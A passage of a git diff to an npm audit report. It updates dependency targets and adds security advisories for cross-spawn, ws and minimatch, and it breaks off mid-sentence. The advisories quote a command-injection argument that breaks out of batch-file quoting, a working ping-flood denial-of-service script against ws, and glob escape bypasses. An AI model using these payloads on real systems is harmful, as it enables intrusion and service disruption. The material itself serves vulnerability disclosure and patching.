@@ -83,7 +83,7 @@
         }
       ],
       "module": "js-yaml",
-      "target": "4.3.2",
+      "target": "4.3.3",
       "depth": 5
     },
     {
@@ -148,7 +148,7 @@
         }
       ],
       "module": "rollup",
-      "target": "4.69.1",
+      "target": "4.70.0",
       "depth": 3
     },
     {
@@ -185,7 +185,7 @@
         }
       ],
       "module": "flatted",
-      "target": "3.5.0",
+      "target": "3.6.1",
       "depth": 5
     },
     {
@@ -207,7 +207,7 @@
         }
       ],
       "module": "effect",
-      "target": "3.22.5",
+      "target": "3.22.6",
       "depth": 3
     },
     {
@@ -427,6 +427,13 @@
           "dev": false,
           "optional": false,
           "bundled": false
+        },
+        {
+          "id": 1251030,
+          "path": "apps__docs>storybook>@storybook/core>ws",
+          "dev": false,
+          "optional": false,
+          "bundled": false
         }
       ],
       "module": "ws",
@@ -497,7 +504,7 @@
         }
       ],
       "module": "@babel/core",
-      "target": "7.29.16",
+      "target": "7.29.17",
       "depth": 4
     },
     {
@@ -578,7 +585,7 @@
         }
       ],
       "module": "baseline-browser-mapping",
-      "target": "2.11.41",
+      "target": "2.11.42",
       "depth": 7
     },
     {
@@ -595,6 +602,35 @@
       "module": "source-map-js",
       "target": "1.3.0",
       "depth": 3
+    },
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1250823,
+          "path": ".>@changesets/cli>spawndamnit>cross-spawn",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1251546,
+          "path": ".>@changesets/cli>spawndamnit>cross-spawn",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1251581,
+          "path": ".>@changesets/cli>spawndamnit>cross-spawn",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": "cross-spawn",
+      "target": "7.1.2",
+      "depth": 4
     },
     {
       "action": "review",
@@ -692,6 +728,20 @@
         {
           "id": 1250742,
           "path": "apps__docs>@storybook/react-vite>@joshwooding/vite-plugin-react-docgen-typescript>glob",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1251594,
+          "path": "apps__docs>@storybook/react-vite>@joshwooding/vite-plugin-react-docgen-typescript>glob",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1251594,
+          "path": "apps__docs>eslint>file-entry-cache>flat-cache>rimraf>glob",
           "dev": false,
           "optional": false,
           "bundled": false
@@ -808,6 +858,20 @@
         },
         {
           "id": 1244623,
+          "path": "tools__eslint-config>@typescript-eslint/eslint-plugin>@typescript-eslint/type-utils>@typescript-eslint/typescript-estree>minimatch",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1251034,
+          "path": ".>syncpack>minimatch",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1251034,
           "path": "tools__eslint-config>@typescript-eslint/eslint-plugin>@typescript-eslint/type-utils>@typescript-eslint/typescript-estree>minimatch",
           "dev": false,
           "optional": false,
@@ -5026,6 +5090,238 @@
         "CWE-400"
       ],
       "url": "https://github.com/advisories/GHSA-3g3m-2fjr-6pw4"
+    },
+    "1250823": {
+      "findings": [
+        {
+          "version": "7.0.6",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-ghv9-86vm-4v8m\n- https://nvd.nist.gov/vuln/detail/CVE-2026-137199\n- https://github.com/moxystudio/node-cross-spawn/issues/171\n- https://github.com/moxystudio/node-cross-spawn/pull/191\n- https://github.com/moxystudio/node-cross-spawn/pull/192\n- https://github.com/moxystudio/node-cross-spawn/commit/1b71aa519a2e4f97d1f3ee27f0e2fc24ba17cf1a\n- https://github.com/moxystudio/node-cross-spawn/commit/244ffeaa8473de0080c93ebbf779bb953b94114b\n- https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.7\n- https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.0\n- https://github.com/advisories/GHSA-ghv9-86vm-4v8m",
+      "created": "2026-12-01T02:58:48.000Z",
+      "id": 1250823,
+      "npm_advisory_id": null,
+      "overview": "### Impact\n\nOn Windows, `cross-spawn` runs commands that aren't executables (`.exe` or `.com`), such as batch files (`.bat` or `.cmd`), through `cmd.exe`, and escapes the command and its arguments for it.\n\nA batch file that forwards its arguments, e.g. with `%*`, makes `cmd.exe` parse them a second time. `cross-spawn` only accounted for that second parse when the batch file was an npm cmd-shim located in `node_modules/.bin`. For any other batch file, such as `npm.cmd`, globally installed package shims or user batch files, a crafted argument could break out of its quotes and run arbitrary commands:\n\n```js\nconst spawn = require('cross-spawn');\n\n// Runs calc.exe on Windows\nspawn.sync('npm', ['\" & calc & \"']);\n```\n\nThe following were also affected:\n\n- Batch file detection could be bypassed with trailing dots or spaces in the command name (e.g. `tool.bat `), which Windows strips, similar to Node.js' CVE-2024-36138.\n- `%VAR%` in an argument was expanded if an environment variable named `VAR^` existed.\n- `!VAR!` in an argument was expanded if delayed expansion was enabled in the registry.\n\nApplications are affected if they pass untrusted input as arguments to a command that runs through `cmd.exe` on Windows. Other platforms aren't affected, and neither is `options.shell`, which doesn't escape the command or its arguments by design.\n\n### Patches\n\nThis is fixed in `7.1.0` and `6.0.7`. Batch file arguments are now escaped with double quotes, like Rust does since the BatBadBut vulnerability (CVE-2024-24576), `%` is neutralized, `cmd.exe` runs with `/e:on /v:off`, batch files are detected after stripping trailing dots and spaces, and line breaks, which `cmd.exe` can't escape, are rejected with a `TypeError`.\n\nSome limitations can't be fixed by any escaping, such as batch files that use `%~1` unquoted. Please see the \"Windows argument escaping\" section of the README.\n\n### Workarounds\n\nValidate untrusted input so that only a safe subset is allowed, and call executables directly rather than through batch files.\n\n### Credits\n\nThanks to Duong Bui Thai ([LinkedIn](https://www.linkedin.com/in/thaiducng/)) for privately reporting the quote breakout through batch files outside `node_modules/.bin` and the `!VAR!` expansion under delayed expansion, and to @mohd-akram for publicly reporting the batch file injection in #171.",
+      "reported_by": null,
+      "title": "cross-spawn: Command injection on Windows when spawning batch files",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-137199"
+      ],
+      "access": "public",
+      "severity": "critical",
+      "module_name": "cross-spawn",
+      "vulnerable_versions": ">=7.0.0 <7.1.0",
+      "github_advisory_id": "GHSA-ghv9-86vm-4v8m",
+      "recommendation": "Upgrade to version 7.1.0 or later",
+      "patched_versions": ">=7.1.0",
+      "updated": "2026-12-01T02:58:49.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-78"
+      ],
+      "url": "https://github.com/advisories/GHSA-ghv9-86vm-4v8m"
+    },
+    "1251030": {
+      "findings": [
+        {
+          "version": "8.18.3",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/websockets/ws/security/advisories/GHSA-37g9-w4hg-h9qr\n- https://nvd.nist.gov/vuln/detail/CVE-2026-140009\n- https://github.com/websockets/ws/commit/560e071478550f1227271b09993caff97753f1a1\n- https://github.com/websockets/ws/commit/718c33c8e1ca09a01403eaddea9119b02a63ccfe\n- https://github.com/websockets/ws/commit/8a10a6ad25b04b6a02c56d7237792b7e4ade12b7\n- https://github.com/websockets/ws/commit/ace7248f685b10a87eff882e66c5b37fbee03d63\n- https://github.com/websockets/ws/releases/tag/5.2.8\n- https://github.com/websockets/ws/releases/tag/6.2.7\n- https://github.com/websockets/ws/releases/tag/7.5.14\n- https://github.com/websockets/ws/releases/tag/8.23.0\n- https://github.com/advisories/GHSA-37g9-w4hg-h9qr",
+      "created": "2026-12-01T18:12:48.000Z",
+      "id": 1251030,
+      "npm_advisory_id": null,
+      "overview": "### Impact\n\nA malicious peer can flood the other peer with Ping frames while stopping reads, forcing it to buffer Pong frames that are automatically sent in response until memory is exhausted, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(125);\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    ws.pause();\n\n    (function ping() {\n      ws.ping(data, function (err) {\n        if (err) return;\n        ping();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.23.0 (https://github.com/websockets/ws/commit/ace7248f685b10a87eff882e66c5b37fbee03d63) and backported to ws@7.5.14 (https://github.com/websockets/ws/commit/718c33c8e1ca09a01403eaddea9119b02a63ccfe), ws@6.2.7 (https://github.com/websockets/ws/commit/8a10a6ad25b04b6a02c56d7237792b7e4ade12b7), and ws@5.2.8 (https://github.com/websockets/ws/commit/560e071478550f1227271b09993caff97753f1a1).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by enforcing rate-limiting combined with heartbeats, or by setting the `autoPong` option to `false`, if available.\n\n### Credits\n\nThe vulnerability was responsibly disclosed by multiple reporters:\n\n- [Younghun Ko](https://github.com/koyokr)\n- [G0r4ni8](https://github.com/kigma00)\n- [fizzbeom](https://github.com/fizzbeom)\n- [Huynh Cong Hieu](https://github.com/Drakie14)\n- [Joseph Devasia](https://github.com/josephdevasia1)\n- [elba.code](https://github.com/apflffhtm)\n- [Eshan Singh](https://github.com/R0X4R)\n- [Zachariah Mithani](https://github.com/zachariah-mithani)",
+      "reported_by": null,
+      "title": "ws: Memory exhaustion DoS via unbounded automatic pong responses",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-140009"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "ws",
+      "vulnerable_versions": ">=8.0.0 <8.23.0",
+      "github_advisory_id": "GHSA-37g9-w4hg-h9qr",
+      "recommendation": "Upgrade to version 8.23.0 or later",
+      "patched_versions": ">=8.23.0",
+      "updated": "2026-12-01T18:12:49.000Z",
+      "cvss": {
+        "score": 7.5,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+      },
+      "cwe": [
+        "CWE-400",
+        "CWE-770"
+      ],
+      "url": "https://github.com/advisories/GHSA-37g9-w4hg-h9qr"
+    },
+    "1251034": {
+      "findings": [
+        {
+          "version": "9.0.5",
+          "paths": []
+        },
+        {
+          "version": "9.0.3",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/isaacs/minimatch/security/advisories/GHSA-c859-jr93-m5j4\n- https://nvd.nist.gov/vuln/detail/CVE-2026-140006\n- https://github.com/isaacs/minimatch/commit/784603e09641970d2ba2caf8c73a95d1015cc67d\n- https://github.com/advisories/GHSA-c859-jr93-m5j4",
+      "created": "2026-12-01T18:06:47.000Z",
+      "id": 1251034,
+      "npm_advisory_id": null,
+      "overview": "### Summary\n\n`minimatch.escape()` is documented to \"Escape all magic characters in a glob pattern, so that it will only ever match literal strings.\" (README, section `minimatch.escape(pattern, options = {})`). In minimatch 11.0.5 (latest release; `main` is at the `v11.0.5` tag, commit `ea0a4a6`) four classes of input break that contract:\n\n1. A leading `!` is left unescaped. `escape('!secret.txt')` returns `'!secret.txt'`, which is a negated pattern. It matches every path except `secret.txt`, for example `passwd`. This holds in POSIX mode and in `windowsPathsNoEscape` mode.\n2. A leading `#` is left unescaped. `escape('#notes.md')` returns `'#notes.md'`, which is a comment pattern. It matches nothing, including `#notes.md`. This holds in both modes.\n3. An escaped backslash does not survive brace expansion. For the user text `x\\*` (x, backslash, star), `escape()` returns `x\\\\\\*`. Alone, that pattern matches only the literal. When the pattern also contains a brace group, brace-expansion turns `\\\\` back into a single `\\`, so the `*` becomes a live wildcard. The brace group can come from the caller (`escape(u) + '.{js,ts}'`) or, with default options, from the user text itself (`escape('x\\\\*{,}')`).\n4. With `{ windowsPathsNoEscape: true, magicalBraces: true }`, `escape('x{a,b}')` returns `x[{]a,b[}]`. Brace-expansion does not know `[...]` classes and expands it to `x[]a]` and `x[b[]`. The pattern matches `xa` and does not match `x{a,b}`.\n\nThe README documents negation and comments for patterns in general (README lines 484-493). The `escape()` section does not mention them, and its contract (\"only ever match literal strings\") is what callers rely on. The README warns that building a matcher from untrusted user patterns is unsafe. `escape()` is the documented way to make text match only as a literal (README.md:213-214), which is how callers embed untrusted text. These cases are inside that boundary. Behaviors 1 and 3 widen a match (fail open for an allowlist). Behavior 2 empties a match (fail open for a denylist or ignore list). Behavior 4 does both.\n\n### Details\n\nAll line numbers refer to tag `v11.0.5`. brace-expansion line numbers refer to brace-expansion 5.0.12, the version installed under `^5.0.12` at test time, file `dist/commonjs/index.js`.\n\n**Behavior 1: leading `!`.**\n- `src/escape.ts:22-24`: the comment states that `!` needs no escaping because the parens that make extglobs magic are escaped. That is true for `!(...)`. It ignores pattern-level negation.\n- `src/escape.ts:25-32`: none of the four branches escapes `!`. They escape `?*()[]`, plus `\\` in POSIX mode and `{}` with `magicalBraces`. A leading `!` passes through.\n- `src/index.ts:1360-1374` (`parseNegate`, called from `make()` at `src/index.ts:730`): every leading `!` toggles `this.negate` and is stripped. `match()` then inverts the result.\n- `\\!` is already a supported way to write a literal `!`. `test/patterns.js:260` has the entry `['!\\\\!a*', ['a!b', 'd', 'e', '\\\\!a']]`, which excludes `!ab` and `!abc`. The POSIX part of the fix uses that existing syntax, and `unescape()` already reverses it.\n- `test/escape-has-magic.js` checks the `unescape()` round trip and `hasMagic() === false` for every entry in `test/patterns.js`. That list includes `'!a*'` (line 251), `'!\\\\!a*'` (line 260) and `'# ignore this'` (line 327). The test never checks `negate` or `comment`. A negated literal pattern reports `hasMagic() === false`, so the suite passes. Measured on 11.0.5 with the port described under Suggested fix: 811 of 811 upstream assertions pass, and 6 of 784 added `negate`/`comment` assertions fail (`'!a*'`, `'!\\\\!a*'` and `'# ignore this'`, each in POSIX and Windows mode).\n\n**Behavior 2: leading `#`.**\n- `src/escape.ts:25-32`: no branch handles `#`.\n- `src/index.ts:118-120` (`minimatch()` shortcut) and `src/index.ts:719-722` (`make()`): a pattern whose first character is `#` is a comment. `minimatch()` returns `false` and `Minimatch` builds an empty set.\n\n**Behavior 3: escaped backslash collapsed by brace expansion.**\n- `src/escape.ts:28` and `src/escape.ts:32`: a literal `\\` is escaped as `\\\\` and a literal `*` as `\\*`. The user text `x\\*` becomes `x\\\\\\*`.\n- `src/index.ts:733` calls `#expandBraces()`, which reaches `braceExpand()` at `src/index.ts:243-257`. When the pattern contains any `{...}` group, `src/index.ts:256` passes the whole pattern to brace-expansion `expand()`.\n- brace-expansion `index.js:16` (`slashPattern = /\\\\\\\\/g`) and `index.js:54-61` (`escapeBraces`) replace each `\\\\` pair with a sentinel. `index.js:62-69` (`unescapeBraces`, applied to every result at `index.js:125`) turns that sentinel into one `\\` (line 64). `x\\\\\\*.{js,ts}` therefore expands to `x\\\\*.js` and `x\\\\*.ts`. In minimatch syntax that is an escaped backslash followed by a live `*`.\n- With default options, `escape()` leaves `{` and `}` as they are (see the related note below). The user text can then supply the brace group, and the caller appends nothing: `escape('x\\\\*{,}')` returns `x\\\\\\*{,}`, which expands to `x\\\\*` twice and matches `x\\anything`. Commit 0d27f1c, which added `magicalBraces` to `escape()`, states that it resolves #234. Neither that commit nor its tests cover braces that turn an escaped `*` into a wildcard. Its tests in `test/escape-has-magic.js` compare `escape()` and `unescape()` strings only, and none of their inputs contains `*`. With `magicalBraces: true` in POSIX mode the user braces are escaped, so a brace group from the caller is required.\n- The same collapse drops a literal backslash in front of an escaped brace: `escape('\\\\{', { magicalBraces: true }) + '.{js,ts}'` gives `\\\\\\{.{js,ts}`, which does not match `\\{.js` on 11.0.5.\n- The control case without a brace group is correct. The defect is only in the brace-expansion step.\n- A large numeric range such as `{1..5000}` (100 or more values, `src/index.ts:263`) is matched without brace-expansion in 11.0.5, so that suffix alone does not trigger behavior 3.\n\n**Behavior 4: `windowsPathsNoEscape` + `magicalBraces`.**\n- `src/escape.ts:26-27`: in this mode every magic character, including `{` and `}`, is wrapped in a one-character class: `x{a,b}` becomes `x[{]a,b[}]`. The README and the JSDoc at `src/escape.ts:6-10` justify this by saying a character class \"can only be satisfied by that exact character\".\n- `src/index.ts:599-601`: in this mode backslashes are converted to `/` before parsing, so brace-expansion's `\\{` escape is not available to `escape()`.\n- `src/index.ts:251-256`: the brace check regex and brace-expansion both see `{]a,b[}` as a brace set. brace-expansion splits it at the comma into `x[]a]` and `x[b[]`. `hasMagic()` returns `true` and the literal does not match itself.\n\n**Related note (not a numbered behavior): default options leave braces live.**\nWith default options, and with `windowsPathsNoEscape` alone, `escape()` does not escape `{` or `}`. On 11.0.5, `escape('x{a,b}')` returns `x{a,b}`, which matches `xa` and does not match `x{a,b}`. The same holds with `{ windowsPathsNoEscape: true }`. The JSDoc at `src/escape.ts:12-13` says braces are escaped only with `magicalBraces`. The README sentence has no such qualifier. Commit 0d27f1c (\"Support `magicalBraces` option in escape/unescape\") states that it resolves #234. It made brace escaping opt-in and kept the default. The text of issue #234 itself was not read from this environment. This report treats the gap as a documentation issue, and the fix below does not change it. Either the README should state the `magicalBraces` requirement, or the default should escape braces. The bisection shows the gap in every release from 7.4.0 to 11.0.5.\n\n## Suggested fix\n\nTwo parts. Behaviors 1 and 2 are fixed in `src/escape.ts`. Behaviors 3 and 4 cannot be fixed in `escape.ts` alone: every encoding of a literal backslash (`\\\\`, `[\\\\]`) and every class encoding of a brace (`[{]`) is rewritten by brace-expansion. The fix for those belongs in `braceExpand()` in `src/index.ts`, which is the single path to brace-expansion (`#expandBraces()` and all its fallbacks call it).\n\n`src/escape.ts`:\n\n```ts\nexport const escape = (\n  s: string,\n  {\n    windowsPathsNoEscape = false,\n    magicalBraces = false,\n  }: Pick<MinimatchOptions, 'windowsPathsNoEscape' | 'magicalBraces'> = {},\n) => {\n  // Inside the pattern, +@! need no escape because the parens that make\n  // them magic are escaped. At the start of the pattern, '!' negates and\n  // '#' makes a comment, so the first character is handled below.\n  const e =\n    magicalBraces ?\n      windowsPathsNoEscape ?\n        s.replace(/[?*()[\\]{}]/g, '[$&]')\n      : s.replace(/[?*()[\\]\\\\{}]/g, '\\\\$&')\n    : windowsPathsNoEscape ? s.replace(/[?*()[\\]]/g, '[$&]')\n    : s.replace(/[?*()[\\]\\\\]/g, '\\\\$&')\n  const c = e.charAt(0)\n  if (c === '#') {\n    return (windowsPathsNoEscape ? '[#]' : '\\\\#') + e.slice(1)\n  }\n  if (c === '!') {\n    // '[!]' does not work: '[!' opens a negated class. See options (a)\n    // and (b) below for windowsPathsNoEscape mode.\n    return (windowsPathsNoEscape ? '@(!)' : '\\\\!') + e.slice(1)\n  }\n  return e\n}\n```\n\n`src/unescape.ts`, at the top of `unescape()` (option (a) only):\n\n```ts\n  if (windowsPathsNoEscape && s.startsWith('@(!)')) {\n    return '!' + unescape(s.slice(4), { windowsPathsNoEscape, magicalBraces })\n  }\n```\n\n`src/index.ts`, `braceExpand()`, replacing the final `return expand(...)`:\n\n```ts\n  // brace-expansion turns each '\\\\' into '\\'. Double every pair, so an\n  // escaped backslash comes back as '\\\\' and cannot make the next escape\n  // a live magic character.\n  let p = pattern.replace(/\\\\\\\\/g, '\\\\\\\\\\\\\\\\')\n  // brace-expansion does not know [...] classes. In windowsPathsNoEscape\n  // mode escape() writes a literal brace as '[{]' or '[}]'. Escape the\n  // brace inside the class; brace-expansion removes that backslash again.\n  if (options.windowsPathsNoEscape || options.allowWindowsEscape === false) {\n    p = p.replace(/\\[([{}])\\]/g, '[\\\\$1]')\n  }\n  return expand(p, { max: options.braceExpandMax })\n```\n\nWhy this is safe:\n- brace-expansion 5.0.12 matches `\\\\` pairs left to right before it looks at `\\{`, `\\}`, `\\,` and `\\.` (`index.js:54-61`). The doubling regex also works left to right. Each run of backslashes keeps its parity, so a trailing odd backslash still escapes the next character exactly as before. The only change is that `\\\\` now comes back as `\\\\`.\n- The `[\\{]` and `[\\}]` rewrite runs only in `windowsPathsNoEscape` mode. On the `Minimatch` path, `src/index.ts:599-601` has already turned every backslash into `/`, so the inserted backslash is the only one in the string. brace-expansion turns `\\{` back into `{` (`index.js:62-69`), so the result contains `[{]` again.\n- There is no fallback path. The earlier draft of this fix picked two sentinel characters from U+E000..U+F8FF and fell back to the unprotected `expand()` when the input contained all of them. User text could force that fallback. Measured with that earlier `braceExpand()` change applied to 11.0.5: checks 3, 3b, 4 and 4b pass, and P3 and P4 still fail (3 failed assertions; the PoC prints `8 assertion(s) failed` because that build does not include the `escape.ts` change, so checks 1, 1w, 2 and 2w also fail). This version picks no sentinel, so no input can exhaust one, and every pattern goes through the protected path. A fix that does need sentinels must return `[pattern]` (no expansion) when none is free.\n- The doubling depends on brace-expansion's current escape handling. minimatch 11.0.5 requires `^5.0.12`. PoC checks 3 and 3b should become tests so a change in brace-expansion is caught.\n\nWindows mode and a leading `!`: there is no clean encoding. `[!` opens a negated class, and backslash is a path separator in this mode. Measured on 11.0.5 in Windows mode with a trailing `a`: `[!]a`, `[\\!]a`, `[[=!=]]a`, `[[.!.]]a` and `./!a` do not match `!a`, and `[!-!]a` matches `ba` and not `!a`. Only `@(!)a` matches `!a` and nothing else among `!a`, `ba`, `a`, `!`, `b`, and it needs extglob. The two options, with measured trade-offs (port of `test/escape-has-magic.js`, 811 upstream assertions):\n\n| Option | `escape('!a', win)` | PoC | Upstream assertions | Trade-off |\n|---|---|---|---|---|\n| (a) `@(!)` plus the `unescape()` change (shown above) | `@(!)a` | all assertions passed | 804 pass, 7 fail | `hasMagic()` returns `true` for the 7 win32 entries that start with `!` (`'!a*'` twice, `'!!a*'`, `'!\\\\!a*'`, `'!(.a\\|js)@(.*)'`, `'!()y'` twice). Those expectations must change. With `noext: true` the pattern matches neither `!a` nor `b` (fails closed). |\n| (a0) `@(!)` without the `unescape()` change | `@(!)a` | all assertions passed | 797 pass, 14 fail | The same 7 `hasMagic()` failures plus 7 failed win32 `unescape()` round trips. |\n| (b) leave a leading `!` unescaped in Windows mode | `!a` | 1 assertion failed (1w: `passwd` matches) | 811 pass, 0 fail | Behavior 1 remains in Windows mode. Callers must pass `nonegate: true`; with it, `!a` matches `!a` and not `b`. Document this in the README. |\n\n`[#]` for a leading `#` passes the upstream assertions in all three variants. Option (a) is the version verified below.\n\nBehavior change for patterns that do not come from `escape()`: an escaped backslash next to a brace group now stays a literal backslash. On 11.0.5, `{src,lib}/a\\\\b.js` (intended: the literal file `a\\b.js`) expands to `src/a\\b.js` and `lib/a\\b.js`, matches `src/ab.js` and does not match `src/a\\b.js`. With the fix it matches `src/a\\b.js` and not `src/ab.js`. Likewise `a\\\\{b,c}` matched `ab` and now matches `a\\b`. This is a correctness bug fix outside the security scope, but it is visible to users and belongs in the changelog. The public `minimatch.braceExpand()` output changes for the same patterns. No pattern in `test/patterns.js` changes (see the differential below).\n\nLocal verification. The three changes were applied to a fresh copy of the installed 11.0.5 `dist/commonjs` and `dist/esm` files, with unpatched 11.0.5 as the control. Variants a0 and b were tested the same way. The TypeScript above was not compiled. The upstream `tap` suite was not run.\n\n- PoC (`poc.js` above): unpatched 11.0.5 prints `14 assertion(s) failed`. Patched: `all assertions passed`. That covers all 11 checks: 1, 1w, 2, 2w, 3, 3b (user-supplied braces), 3c, 4, 4b, P3 and P4 (the private-use-character fallback bypass).\n- Port of `test/escape-has-magic.js` (the `tap` snapshot is replaced by a comparison of `[set, hasMagic()]` with unpatched 11.0.5):\n\n  | Build | Upstream assertions | Snapshot substitute | Added `negate`/`comment` assertions |\n  |---|---|---|---|\n  | 11.0.5 | 811 pass, 0 fail | 196 of 196 equal | 778 pass, 6 fail |\n  | option (a) | 804 pass, 7 fail | 196 of 196 equal | 784 pass, 0 fail |\n  | option (a0) | 797 pass, 14 fail | 196 of 196 equal | 784 pass, 0 fail |\n  | option (b) | 811 pass, 0 fail | 196 of 196 equal | 782 pass, 2 fail |\n\n  All 7 failures for option (a) are the win32 `hasMagic() === false` assertions listed in the table above.\n- Differential over `test/patterns.js` (unpatched 11.0.5 against option (a)): 196 string patterns, matched against the 135 distinct file names in the expected-result lists of that file. `braceExpand()` output: 196 comparisons, 0 differences. Match results: 26,460 comparisons, 0 differences. The script also escapes every pattern in four modes (POSIX, POSIX + `magicalBraces`, Windows, Windows + `magicalBraces`) and checks that the escaped pattern matches its own literal. In Windows mode the literal is compared with backslashes converted to `/`, because backslash is a path separator in that mode. Unpatched: 15, 6, 15 and 15 misses. Patched: 12, 3, 12 and 3. The patch fixes 21 misses and introduces none. The 30 that remain are the related default-brace note (9 brace entries, 8 distinct patterns because `*(a|{b|c,c})` appears twice in `test/patterns.js`, in POSIX and Windows mode without `magicalBraces`: 18 misses) and 3 patterns with `..` segments in all four modes (12 misses), which is path normalization.\n- Random inputs: 20,000 inputs of 1 to 6 characters over `!#\\*?{},[]()ab.+@-`, with `magicalBraces: true`, POSIX and Windows mode, with and without an appended `.{js,ts}`. Each escaped pattern is checked against its literal and against the probe paths `a`, `ab`, `passwd`, `a.js`, `b.js`, `x` and the empty string. In Windows mode the literal is compared with backslashes converted to `/`, because backslash is a path separator in that mode. In the `.{js,ts}` mode, `.js` is appended to the literal and to each probe path that does not already end in `.js`. A self-miss is a pattern that does not match its literal. An over-match is a pattern that matches at least one probe path.\n\n  | Mode | 11.0.5 self-misses / over-matches | option (a) self-misses / over-matches |\n  |---|---|---|\n  | POSIX | 163 / 2099 | 0 / 0 |\n  | POSIX + `.{js,ts}` | 4516 / 2886 | 0 / 0 |\n  | Windows | 171 / 2107 | 16 / 16 |\n  | Windows + `.{js,ts}` | 163 / 2099 | 0 / 0 |\n\n  The 16 remaining Windows cases are two distinct strings, `@@\\..` and `![\\..`, each generated 8 times. Each case is both a self-miss and an over-match. Both strings end in a backslash followed by `..`, which becomes a `..` path segment. That is path normalization, not escaping.\n\nTests to add:\n- `escape('!x')`, `escape('#x')`, `escape('x\\\\*') + '.{a,b}'`, and `escape('x{a,b}', { windowsPathsNoEscape: true, magicalBraces: true })` must each match the literal and must not match `x`, `a`, or `passwd`.\n- `escape('x\\\\*{,}')` with default options must not match `x\\anything`.\n- `escape('!a', { windowsPathsNoEscape: true })` must match `!a` and not `b`. The `noext: true` behavior must be decided and asserted.\n- Escaped text that contains every character from U+E000 to U+F8FF, plus `.{js,ts}`, must not match a wildcard path.\n- `test/escape-has-magic.js` should assert `negate === false` and `comment === false`. With option (a), its win32 `hasMagic()` expectations for inputs that start with `!` change to `true`.\n\n## Affected versions by behavior\n\nGHSA form field: `>= 7.4.0, <= 11.0.5`. `escape()` first shipped in 7.4.0 (commit `327cb60`). 7.3.0 has no `escape` export. Per behavior:\n\n- Behavior 1 (leading `!`) and behavior 2 (leading `#`): `>= 7.4.0, <= 11.0.5`, no gaps. The brace-expansion version has no effect.\n- Behavior 3 (escaped backslash plus brace group, including 3b): depends on the brace-expansion version that is installed. Vulnerable with brace-expansion 2.x (all 12 releases, 2.0.0 to 2.1.7) and with 5.0.4 to 5.0.12. Not vulnerable with 4.0.0, 4.0.1, 5.0.2, 5.0.3 and `@isaacs/brace-expansion` 5.0.0 and 5.0.1. Those turn `x\\\\\\*.{js,ts}` into `x\\..js` and `x\\..ts`, so even the literal stops matching (fails closed). On a fresh install that gives `>= 7.4.0 < 10.0.0 || 10.0.1 || >= 10.1.3 <= 11.0.5`. 9.0.6 to 9.0.8, 10.1.3 and 10.2.0 to 10.2.4 declare `^5.0.2` and are not affected when a lockfile pins brace-expansion 5.0.2 or 5.0.3. 10.0.0 and 10.0.2 (`^4.x`) and 10.0.3 to 10.1.2 (`@isaacs/brace-expansion ^5.0.x`) are not affected.\n- Behavior 4 (`windowsPathsNoEscape` + `magicalBraces`): `>= 10.1.0, <= 11.0.5`, no gaps. `escape()` gained the `magicalBraces` option in 10.1.0 (commit `0d27f1c`). Before that it returns `x{a,b}` unchanged, which is the related default-brace note, not behavior 4.\n\nBisection: all 50 releases from 7.3.0 to 11.0.5 were installed, each in its own directory with `npm i --ignore-scripts minimatch@V`, and tested in one process per install. Results on a fresh install (B3 and B3b gave the same result in every release):\n\n| minimatch | brace-expansion declared -> installed | B1 | B2 | B3 / B3b | B4 |\n|---|---|---|---|---|---|\n| 7.3.0 | ^2.0.1 -> 2.1.7 | no `escape()` | - | - | - |\n| 7.4.0 - 9.0.5 | ^2.0.1 or ^2.0.2 -> 2.1.7 | yes | yes | yes | option absent |\n| 9.0.6 - 9.0.8 | ^5.0.2 -> 5.0.12 | yes | yes | yes | option absent |\n| 9.0.9 | ^2.0.2 -> 2.1.7 | yes | yes | yes | option absent |\n| 10.0.0 | ^4.0.0 -> 4.0.1 | yes | yes | no (fails closed) | option absent |\n| 10.0.1 | ^2.0.1 -> 2.1.7 | yes | yes | yes | option absent |\n| 10.0.2 | ^4.0.1 -> 4.0.1 | yes | yes | no (fails closed) | option absent |\n| 10.0.3 | @isaacs ^5.0.0 -> 5.0.1 | yes | yes | no (fails closed) | option absent |\n| 10.1.0 - 10.1.2 | @isaacs ^5.0.0 or ^5.0.1 -> 5.0.1 | yes | yes | no (fails closed) | yes |\n| 10.1.3 - 10.2.4 | ^5.0.2 -> 5.0.12 | yes | yes | yes | yes |\n| 10.2.5 - 10.2.6 | ^5.0.5 or ^5.0.8 -> 5.0.12 | yes | yes | yes | yes |\n| 11.0.0 - 11.0.5 | ^5.0.12 -> 5.0.12 | yes | yes | yes | yes |\n\nThe brace-expansion boundary was confirmed with npm `overrides`: minimatch 10.2.0 with 